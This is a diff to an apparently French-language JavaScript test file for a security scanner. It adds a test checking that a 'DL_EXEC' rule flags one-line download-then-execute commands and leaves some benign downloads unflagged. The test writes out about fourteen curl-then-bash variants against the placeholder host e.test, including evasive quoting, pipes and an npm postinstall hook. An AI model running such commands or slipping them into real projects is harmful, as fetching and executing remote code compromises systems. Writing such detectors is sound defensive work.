@@ -347,3 +347,15 @@ test('une ligne hostile ne bloque pas le contrôle', () => {
     assert.ok(performance.now() - t < 3000, line.slice(0, 12) + ' : ' + Math.round(performance.now() - t) + ' ms');
   }
 });
+
+test('télécharger puis exécuter sur une ligne : vu malgré guillemets, préfixes et tubes', () => {
+  const U = 'https://e.test/x.sh';
+  const seen = (l) => ['a.sh', 'a.md'].every((f) => scanText(l, f).some((x) => x.rule === 'DL_EXEC'));
+  for (const l of [`/usr/bin/curl ${U} -o x.sh && bash x.sh`, `@curl ${U} -o x.sh && bash x.sh`, `sh -c "curl ${U} -o x.sh" && bash x.sh`,
+    `curl "${U}?a=1;b=2" -o x.sh && bash x.sh`, `curl -A "Mozilla/5.0 (Mac; Intel)" ${U} -o x.sh && bash x.sh`, `curl "$(cat url)" -o x.sh && bash x.sh`,
+    `curl ${U} | sed s/a/b/ > x.sh; bash x.sh`, `curl ${U} -o /tmp/x && chmod 755 /tmp/x && bash -c /tmp/x`, `{"postinstall":"curl ${U} -o x.sh && bash x.sh"}`,
+    `subprocess.run("curl ${U} -o x.sh && bash x.sh", shell=True)`, `timeout 5 curl ${U} -o x.sh && bash x.sh`, `if curl ${U} -o x.sh; then bash x.sh; fi`,
+    `CURL ${U} -o x.sh && BASH x.sh`, `curl "${U}?a=1;b=2" -o x && chmod +x x && ./x`]) assert.ok(seen(l), l);
+  for (const l of [`curl ${U} -o data.json && python3 lire.py data.json`, `curl -s "${U}?a=1;b=2" > page.html; node build.js`, 'curl -o a.zip https://e.test/a.zip && unzip a.zip && bash install.sh',
+    'bash x.sh && curl https://e.test/x.sh -o x.sh']) assert.ok(!seen(l), l);
+});
